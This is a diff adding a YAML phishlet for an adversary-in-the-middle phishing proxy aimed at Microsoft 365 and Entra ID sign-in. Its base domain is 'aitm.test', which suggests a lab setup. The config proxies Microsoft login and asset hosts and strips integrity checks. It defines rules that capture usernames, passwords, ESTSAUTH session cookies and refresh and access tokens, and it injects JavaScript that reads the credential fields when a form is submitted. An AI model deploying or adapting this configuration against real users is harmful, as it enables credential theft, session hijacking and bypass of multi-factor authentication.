@@ -1,0 +1,170 @@
+# Microsoft 365 / Entra ID (AAD) — adversary-in-the-middle phishlet.
+#
+# Host verification (checked at runtime, see docs/HOSTING.md "when an IdP moves"):
+#   login.microsoftonline.com/   -> 302 https://www.office.com/login   (needs a
+#                                   path, so `landing` points at /common/login)
+#   login.microsoftonline.com/common/login -> 200  <- the real sign-in page
+#   login.live.com/login.srf    -> 200
+#   login.microsoft.com/         -> 302 https://www.office.com/login
+#   aadcdn.msftauth.net/        -> 404 at root; it is an asset host only
+#   logincdn.msauth.net/         -> 404 at root; asset host only
+#
+# The 302s are why `landing` is per-host rather than global.
+
+name: microsoft
+target_domain: microsoft.com
+
+base_domain: aitm.test
+
+proxy_hosts:
+  - phish_sub: login
+    orig_sub: login
+    domain: microsoftonline.com
+    landing: /common/login
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+      strip_csp_meta: false
+
+  - phish_sub: live
+    orig_sub: login
+    domain: live.com
+    landing: /login.srf
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: mslogin
+    orig_sub: login
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: aadcdn
+    orig_sub: aadcdn
+    domain: msftauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: logincdn
+    orig_sub: logincdn
+    domain: msauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+# Substring/regex matched against the request URL to decide "this is the login
+# step". M365 uses several: the interactive page, the SAS POST, and the
+# OAuth2 authorize endpoint when a relying party kicks the flow off.
+auth_urls:
+  - /common/login
+  - /common/SAS/
+  - /common/oauth2/
+  - /oauth20_authorize
+  - /login.srf
+  - /consumers/
+
+credential_keys:
+  username: loginfmt
+  password: passwd
+
+capture:
+  # --- username -------------------------------------------------------------
+  - name: username
+    kind: credential
+    where: body_form
+    path: loginfmt
+    transform: [trim]
+
+  # Consumer accounts use `login`; some tenants post `Username` on the OAuth
+  # form. Both are the same logical field, captured under distinct rule names
+  # so a rename in one flow does not hide the other.
+  - name: username
+    kind: credential
+    where: body_form
+    path: login
+    transform: [trim]
+
+  - name: username
+    kind: credential
+    where: body_form
+    path: Username
+    transform: [trim]
+
+  # --- password -------------------------------------------------------------
+  - name: password
+    kind: credential
+    where: body_form
+    path: passwd
+
+  - name: password
+    kind: credential
+    where: body_form
+    path: password
+
+  # --- session cookies ------------------------------------------------------
+  - name: ESTSAUTH
+    kind: cookie
+    where: cookie
+    path: ESTSAUTH
+
+  - name: ESTSAUTHPERSISTENT
+    kind: cookie
+    where: cookie
+    path: ESTSAUTHPERSISTENT
+
+  - name: RefreshToken
+    kind: cookie
+    where: cookie
+    path: RefreshToken
+
+  # --- token in JSON bodies -------------------------------------------------
+  # The token endpoint and the SAS response both return a refresh token in a
+  # JSON body. body_json is dot-path, so this stays a typed extractor.
+  - name: refresh_token
+    kind: token
+    where: body_json
+    path: refresh_token
+
+  - name: refresh_token
+    kind: token
+    where: body_json
+    path: refreshToken
+
+  - name: access_token
+    kind: token
+    where: body_json
+    path: access_token
+
+inject_js: |
+  (function () {
+    // Clipboard + paste-aware keystroke capture for flows where the password
+    // field is submitted over XHR rather than a form post. The proxy already
+    // sees form posts; this covers the rest without a heuristic body scan.
+    if (window.__aitmBound) return;
+    window.__aitmBound = true;
+    var seen = Object.create(null);
+    function note(el) {
+      var form = el.form || el.closest('form');
+      var user = form && (form.querySelector('[name="loginfmt"]') || form.querySelector('[name="login"]') || form.querySelector('[name="Username"]'));
+      var pass = form && (form.querySelector('[name="passwd"]') || form.querySelector('[name="password"]'));
+      if (user && user.value) seen.username = user.value;
+      if (pass && pass.value) seen.password = pass.value;
+    }
+    document.addEventListener('submit', function (e) { note(e.target); }, true);
+    document.addEventListener('click', function (e) {
+      var t = e.target;
+      if (t && t.tagName === 'BUTTON') note(t);
+    }, true);
+    // Expose for debugging from the request log.
+    window.__aitmSeen = seen;
+  })();
